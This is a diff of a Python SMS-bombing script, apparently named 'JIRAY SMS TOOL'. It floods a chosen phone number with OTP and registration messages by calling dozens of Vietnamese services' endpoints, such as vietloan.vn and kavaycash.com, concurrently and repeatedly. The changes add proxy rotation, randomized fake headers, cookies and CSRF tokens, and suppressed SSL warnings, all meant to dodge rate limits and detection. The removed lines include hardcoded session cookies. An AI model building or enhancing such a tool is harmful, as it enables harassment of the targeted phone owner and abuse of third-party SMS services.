@@ -1,11 +1,13 @@
 import concurrent
-
-
-from lequangminh import*
+from uavip import *
 import os
+import sys
 from colorama import Fore, Style
 import urllib3
 import time
+
+# Tắt SSL warnings
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 time.sleep(2)
 thanhcong=0
 thatbai=0
@@ -51,73 +53,36 @@ to=generate_random(53)+'-'+generate_random(86)+'-'+generate_random(121)+'_'+gene
 
 
 def call2(phone):
+    try:
+        # Sử dụng SuperRandomHeaders để tạo headers realistic
+        cookies = header_generator.generate_realistic_cookies()
+        headers = header_generator.generate_realistic_headers()
+        
+        # Cập nhật headers cho vietloan.vn
+        headers.update({
+            'authority': 'vietloan.vn',
+            'origin': 'https://vietloan.vn',
+            'referer': 'https://vietloan.vn/register'
+        })
 
+        data = {
+            'phone': phone,
+            '_token': header_generator.generate_csrf_token(),
+        }
 
-    cookies = {
-        '__cfruid': '63a37bafdcd9829166465852342b434e3776b4ae-1703855095',
-        '_gcl_au': '1.1.727757230.1703855098',
-        '_fbp': 'fb.1.1703855098188.1238484689',
-        '_gid': 'GA1.2.749926425.1703855098',
-        '_clck': '15quhef%7C2%7Cfhy%7C0%7C1458',
-        'mousestats_vi': '052f0ae63e6cd789411c',
-        'mousestats_si': 'd7e0d3d9c561f50ecd34',
-        '_tt_enable_cookie': '1',
-        '_ttp': 's-4nP6sF0_lgurBLCF1B-v21xWI',
-        '_ym_uid': '1703855103588718017',
-        '_ym_d': '1703855103',
-        '_ym_isad': '2',
-        '_ym_visorc': 'w',
-        'jslbrc': 'w.20231229130514e7ecb828-a64a-11ee-895c-3ef70195ea5e.A_GS',
-        'XSRF-TOKEN': 'eyJpdiI6IjB5aHdPNmR1NjR6dGxzUERkeGx1bVE9PSIsInZhbHVlIjoidnhMOVhFVkcweE85MHpsazAxS3RrZ1BMZTVTNXZkanB4MXd1bm5Jb0NtdGEydlBkbk5CODhKSTM2L3lQYlJ5MTRTQ3lVVVowc0JtR013QXNkRm1VRmxXdkZIZFpzaGEyUmp4Vy9uSW1nclNsOTIrdFJaSTVQWnBueXc1VDVRZHoiLCJtYWMiOiJmMGExMWJkZjQwZDYyMzFmMTFkNWYyYmJhZDc3MzM1OTlmOGEzMTc3OWI2ZDNkMTdlNTJiYzRmOTNlMzk0NGEzIiwidGFnIjoiIn0%3D',
-        'sessionid': 'eyJpdiI6IkdJYVRuM25xVHJOR0ZqblVOQkpMZ0E9PSIsInZhbHVlIjoiUGR4aU1HZytFMmFrbHdzQmxrRmZaaDN1ZzNSRkdJTnNBUkl3U2IybU5HMTBEN0JQNGkxL2lyV1Rub25tNkt2Mmh4WmRhc3RiSWdDekkxbndQUkVnbnBWczZWYnc0VmRLR3Bwdk94ZEVybnhnNFMzcXhGWEtnMzliMnRLdHlvbXYiLCJtYWMiOiIwYjU0YmI0ZGNmMGM1NGVmMTExNDU3YjAyM2EzYmMwZDdkYWYyZWYyZTM5NTAxMDE4NzkyMGI5MjcxMmE3MmJjIiwidGFnIjoiIn0%3D',
-        'utm_uid': 'eyJpdiI6IlcvNEJKSHZabXZzaE5sWHdDcy9wVlE9PSIsInZhbHVlIjoidkRaWE9nR3AzOHJKZHo4am5TOE1XU1lvb2RyeGczQzExOFRDZzhhWVZSZ0E1MW5oT2JXQU1kYllRSFRCN2Y3VS9kU2F6U3BVVm5NQ3JhaURIVTdkd2FjWXBBU0ZVckZJQXpPczc5eTA0U2gxZXRkUHBmd04zdDdZeDdRMm9xUnEiLCJtYWMiOiI5OGNkMDNjMmQ1MDJlYTRmMDc0YTVlMGE4NmFhYjdkZDI5ODZkZjYzZjFmYmU4MDc1YjIwMmFmYzliZDkwNmY2IiwidGFnIjoiIn0%3D',
-        '_ga_EBK41LH7H5': 'GS1.1.1703855098.1.1.1703855134.24.0.0',
-        '_ga': 'GA1.2.471021909.1703855098',
-        'ec_cache_utm': '81c4b696-a147-509d-1759-988edae7b0b9',
-        'ec_cache_client': 'false',
-        'ec_cache_client_utm': 'null',
-        'ec_png_utm': '81c4b696-a147-509d-1759-988edae7b0b9',
-        'ec_png_client': 'false',
-        'ec_png_client_utm': 'null',
-        'ec_etag_utm': '81c4b696-a147-509d-1759-988edae7b0b9',
-        'ec_etag_client': 'false',
-        'ec_etag_client_utm': 'null',
-        '_clsk': 'g7wdb4%7C1703855136127%7C4%7C1%7Cp.clarity.ms%2Fcollect',
-        'uid': '81c4b696-a147-509d-1759-988edae7b0b9',
-        'client': 'false',
-        'client_utm': 'null',
-    }
-
-    headers = {
-        'authority': 'vietloan.vn',
-        'accept': '*/*',
-        'accept-language': 'en-US,en;q=0.9,vi;q=0.8',
-        'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
-        'dnt': '1',
-        'origin': 'https://vietloan.vn',
-        'referer': 'https://vietloan.vn/register',
-        'sec-ch-ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
-        'sec-ch-ua-mobile': '?0',
-        'sec-ch-ua-platform': '"Windows"',
-        'sec-fetch-dest': 'empty',
-        'sec-fetch-mode': 'cors',
-        'sec-fetch-site': 'same-origin',
-        'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-        'x-requested-with': 'XMLHttpRequest',
-    }
-
-    data = {
-        'phone': phone,
-        '_token': 'LzSrVTbPGjnooEq6rDJnTv6FgLJs2MLlGIZxXwka',
-    }
-
-    response = requests.post(
-        'https://vietloan.vn/register/phone-resend',
-        cookies=cookies,
-        headers=headers,
-        data=data,
-        verify=False
-    )
+        # Sử dụng post_with_proxy thay vì requests.post trực tiếp
+        response = post_with_proxy(
+            'https://vietloan.vn/register/phone-resend',
+            cookies=cookies,
+            headers=headers,
+            data=data,
+            verify=False,
+            timeout=15
+        )
+        return response
+    except Exception as e:
+        print(f"call2 error: {str(e)[:50]}...")
+        pass
 
 
 
@@ -126,72 +91,35 @@ def call2(phone):
 #sms
 
 def call3(phone):
+    try:
+        # Sử dụng SuperRandomHeaders để tạo headers và cookies realistic
+        cookies = header_generator.generate_realistic_cookies()
+        headers = header_generator.generate_realistic_headers()
+        
+        # Cập nhật headers cho vietloan.vn
+        headers.update({
+            'origin': 'https://vietloan.vn',
+            'referer': 'https://vietloan.vn/register'
+        })
 
+        data = {
+            'phone': phone,
+            '_token': header_generator.generate_csrf_token(),
+        }
 
-
-    cookies = {
-        '_fbp': 'fb.1.1720102725444.358598086701375218',
-        '_gcl_au': '1.1.619229570.1720102726',
-        'mousestats_vi': 'acaa606972ae539932c0',
-        '_tt_enable_cookie': '1',
-        '_ttp': 'tGf0fClVBAWb7n4wsYwyYbdPx5W',
-        '_ym_uid': '1720102728534641572',
-        '_ym_d': '1720102728',
-        '_gid': 'GA1.2.557208002.1720622172',
-        '_clck': '14x7a16%7C2%7Cfnc%7C0%7C1646',
-        '_ym_isad': '2',
-        '__cfruid': '92805d7d62cc6333c3436c959ecc099040706b4f-1720628273',
-        '_ym_visorc': 'w',
-        'XSRF-TOKEN': 'eyJpdiI6IjJUcUxmYUFZY3ZGR3hFVFFGS2QybkE9PSIsInZhbHVlIjoidWVYSDZTZmVKOWZ0MFVrQnJ0VHFMOUZEdkcvUXZtQzBsTUhPRXg2Z0FWejV0U3grbzVHUUl6TG13Z09PWjhMQURWN0pkRFl4bzI3Nm9nQTdFUm5HTjN2TFd2NkExTlQ5RjUwZ1hGZEpDaUFDUTkxRVpwRzdTdWhoVElNRVYvbzgiLCJtYWMiOiI0ZTU0MWY5ZDI2NGI3MmU3ZGQwMDIzMjNiYjJjZDUyZjIzNjdkZjc0ODFhNWVkMTdhZWQ0NTJiNDgxY2ZkMDczIiwidGFnIjoiIn0%3D',
-        'sessionid': 'eyJpdiI6InBWUDRIMVE1bUNtTk5CN0htRk4yQVE9PSIsInZhbHVlIjoiMGJwSU1VOER4ZnNlSCt1L0Vjckp0akliMWZYd1lXaU01K08ybXRYOWtpb2theFdzSzBENnVzWUdmczFQNzN1YU53Uk1hUk1lZWVYM25sQ0ZwbytEQldGcCthdUR4S29sVHI3SVRKcEZHRndobTlKcWx2QVlCejJPclc1dkU1bmciLCJtYWMiOiJiOTliN2NkNmY5ZDFkNTZlN2VhODg3NWIxMmEzZmVlNzRmZjU1ZGFmZWYxMzI0ZWYwNDNmMWZmMDljNmMzZDdhIiwidGFnIjoiIn0%3D',
-        'utm_uid': 'eyJpdiI6IlFPQ2UydEhQbC8zbms5ZER4M2t5WWc9PSIsInZhbHVlIjoiaWlBdVppVG9QRjhEeVJDRmhYUGUvRWpMMzNpZHhTY1czTWptMDYvK2VERVFhYzFEaDV1clJBczZ2VzlOSW1YR3dVMDRRUHNYQkMvYWRndS9Kekl5KzhlNU1Xblk5NHVjdmZEcjRKNVE5RXI3cnp0MzJSd3hOVVYyTHNMMDZuT0UiLCJtYWMiOiIyOGVmNGM1NmIyZmZlNTMzZmI5OWIxYzI2NjI3Yzg2Yjg0YTAwODMxMjlkMDE0ZTU3MjVmZTViMjc5MDM1YTE4IiwidGFnIjoiIn0%3D',
-        '_ga': 'GA1.2.1882430469.1720102726',
-        'ec_png_utm': '12044e63-ea79-83c1-269a-86ba3fc88165',
-        'ec_png_client': 'false',
-        'ec_png_client_utm': 'null',
-        'ec_cache_utm': '12044e63-ea79-83c1-269a-86ba3fc88165',
-        'ec_cache_client': 'false',
-        'ec_cache_client_utm': 'null',
-        'ec_etag_client': 'false',
-        'ec_etag_utm': '12044e63-ea79-83c1-269a-86ba3fc88165',
-        'ec_etag_client_utm': 'null',
-        '_clsk': '1kt5hyl%7C1720628299918%7C2%7C1%7Cx.clarity.ms%2Fcollect',
-        '_ga_EBK41LH7H5': 'GS1.1.1720622171.4.1.1720628300.41.0.0',
-        'uid': '12044e63-ea79-83c1-269a-86ba3fc88165',
-        'client': 'false',
-        'client_utm': 'null',
-    }
-
-    headers = {
-        'accept': '*/*',
-        'accept-language': 'vi,vi-VN;q=0.9,fr-FR;q=0.8,fr;q=0.7,en-US;q=0.6,en;q=0.5',
-        'cache-control': 'no-cache',
-        'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
-        'dnt': '1',
-        'origin': 'https://vietloan.vn',
-        'referer': 'https://vietloan.vn/register',
-        'sec-ch-ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
-        'sec-ch-ua-mobile': '?0',
-        'sec-ch-ua-platform': '"Windows"',
-        'sec-fetch-dest': 'empty',
-        'sec-fetch-mode': 'cors',
-        'sec-fetch-site': 'same-origin',
-        'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-        'x-requested-with': 'XMLHttpRequest',
-    }
-
-    data = {
-        'phone': phone,
-        '_token': 'LzSrVTbPGjnooEq6rDJnTv6FgLJs2MLlGIZxXwka',
-    }
-
-    response = requests.post(
-        'https://vietloan.vn/register/phone-resend',
-        cookies=cookies,
-        headers=headers,
-        data=data,
-        verify=False
-    )
+        # Sử dụng post_with_proxy với timeout và retry
+        response = post_with_proxy(
+            'https://vietloan.vn/register/phone-resend',
+            cookies=cookies,
+            headers=headers,
+            data=data,
+            verify=False,
+            timeout=15
+        )
+        return response
+    except Exception as e:
+        print(f"call3 error: {str(e)[:50]}...")
+        pass
 
 
 
@@ -342,31 +270,32 @@ def call7(phone):
 #sms 0
 
 def sms0(phone):
+    try:
+        # Sử dụng uavip để generate headers và cookies
+        cookies = header_generator.generate_realistic_cookies()
+        cookies.update({
+            'csrftoken': header_generator.generate_csrf_token(),
+            'tel': phone,
+        })
+        
+        headers = header_generator.generate_realistic_headers()
+        headers.update({
+            'Host': 'kavaycash.com',
+            'Referer': 'https://kavaycash.com/',
+            'X-Requested-With': 'mark.via.gp',
+        })
 
-    cookies = {
-        'csrftoken': 'jxZ3X9GCAyb74yxGzBAEtd8Ke1TAXESU9qpypmmi6jAkrNC2lOo3vepbv5q29aU7',
-        'tel': phone,
-    }
-
-    headers = {
-        'Host': 'kavaycash.com',
-        'Connection': 'keep-alive',
-        'Cache-Control': 'max-age=0',
-        'Upgrade-Insecure-Requests': '1',
-        'User-Agent': 'Mozilla/5.0 (Linux; Android 9; SM-G973N Build/PQ3B.190801.09191650) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.114 Mobile Safari/537.36',
-        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9',
-        'X-Requested-With': 'mark.via.gp',
-        'Sec-Fetch-Site': 'same-origin',
-        'Sec-Fetch-Mode': 'navigate',
-        'Sec-Fetch-User': '?1',
-        'Sec-Fetch-Dest': 'document',
-        'Referer': 'https://kavaycash.com/',
-        # 'Accept-Encoding': 'gzip, deflate',
-        'Accept-Language': 'vi-VN,vi;q=0.9,en-US;q=0.8,en;q=0.7',
-        # 'Cookie': 'csrftoken=jxZ3X9GCAyb74yxGzBAEtd8Ke1TAXESU9qpypmmi6jAkrNC2lOo3vepbv5q29aU7; tel=0357497741',
-    }
-
-    response = requests.get('https://kavaycash.com/verification/', cookies=cookies, headers=headers)
+        # Sử dụng get_with_proxy thay vì requests.get
+        response = get_with_proxy(
+            'https://kavaycash.com/verification/', 
+            cookies=cookies, 
+            headers=headers,
+            timeout=15
+        )
+        return response
+    except Exception as e:
+        print(f"sms0 error: {str(e)[:50]}...")
+        pass
 
 #sms 1
 
@@ -3400,6 +3329,12 @@ def sms44(phone):
     Datason = json.dumps({"mobile":f"{phone[1:11]}","name":"Tuấn","email":f"cocailondjtcmm12@gmail.com","country_code":"VN","firebase_sms_auth":"true"})
     response = requests.post("https://api.ahamove.com/api/v3/public/user/register", data=Datason, headers=Headers)
 def run(phone, i):
+    # Load lại proxy trước khi chạy
+    if i == 1:
+        print(f"🔄 Đang tải proxy cho lần chạy thứ {i}...")
+        reload_proxies()
+        print(f"📊 Có {get_proxy_count()} proxy khả dụng")
+    
     functions = [
         sms0, sms1, sms2, sms3, sms4, sms7, sms8, sms9, sms10, sms11, sms12, sms13, sms14, sms15, 
         sms17, sms18, sms19, sms20, sms21, sms22, sms23, sms24,
@@ -3414,38 +3349,67 @@ def run(phone, i):
         call7, cc3, call7, cc4, call7, cc5, call7, cc7,
     ]
 
-    with concurrent.futures.ThreadPoolExecutor(max_workers=30) as executor:
+    print(f"🚀 Bắt đầu lần {i} cho số {phone} với {len(functions)} functions")
+    
+    # Sử dụng ít thread hơn để tránh quá tải proxy
+    with concurrent.futures.ThreadPoolExecutor(max_workers=20) as executor:
         futures = [executor.submit(fn, phone) for fn in functions]
+        completed = 0
+        total = len(functions)
+        
         for future in concurrent.futures.as_completed(futures):
             try:
                 future.result()
+                completed += 1
+                print(f"✅ Hoàn thành {completed}/{total}", end='\r')
             except Exception:
-                pass  # Bỏ qua lỗi, không in gì cả
-
-    delay = random.randint(6, 10)
+                completed += 1
+                print(f"⚠️  Hoàn thành {completed}/{total}", end='\r')
+    
+    print(f"\n✅ Hoàn thành lần {i}")
+    
+    delay = random.randint(8, 12)
     for d in range(delay, 0, -1):
-        print(f"[INFO] Đang chờ {d} giây...", end='\r')
+        print(f"⏳ Đang chờ {d} giây trước lần tiếp theo...", end='\r')
         time.sleep(1)
+    print()
 
 import sys
 
 def main():
     # Kiểm tra số lượng tham số
     if len(sys.argv) != 3:
+        print("❌ Sử dụng: python main.py <số_điện_thoại> <số_lần>")
+        print("Ví dụ: python main.py 0123456789 5")
         sys.exit(1)
-        print("nhập só ")  
+        
     phone = sys.argv[1].strip()
     try:
         count = int(sys.argv[2].strip())
     except ValueError:
-        print("số lần.")
+        print("❌ Số lần phải là số nguyên.")
         sys.exit(1)
 
-    print("\nchạy...\n")
-    for i in range(1, count + 1):
-        run(phone, i)
+    print(f"""
+🚀 =========== JIRAY SMS TOOL ===========
+📱 Số điện thoại: {phone}
+🔢 Số lần chạy: {count}
+🌐 Proxy: {get_proxy_count()} proxy khả dụng
+📊 Headers: Random realistic headers
+==========================================
+""")
+    
+    try:
+        for i in range(1, count + 1):
+            print(f"\n🎯 === VÒNG {i}/{count} ===")
+            run(phone, i)
+    except KeyboardInterrupt:
+        print("\n⚠️  Đã dừng bởi người dùng")
+    except Exception as e:
+        print(f"\n❌ Lỗi: {e}")
 
-    print("\nĐã hoàn tất. Cảm ơn bạn đã sử dụng tool của JIRAY!")
+    print(f"\n🎉 Hoàn tất! Đã chạy {count} vòng cho số {phone}")
+    print("💝 Cảm ơn bạn đã sử dụng tool của JIRAY!")
 
 if __name__ == "__main__":
     main()
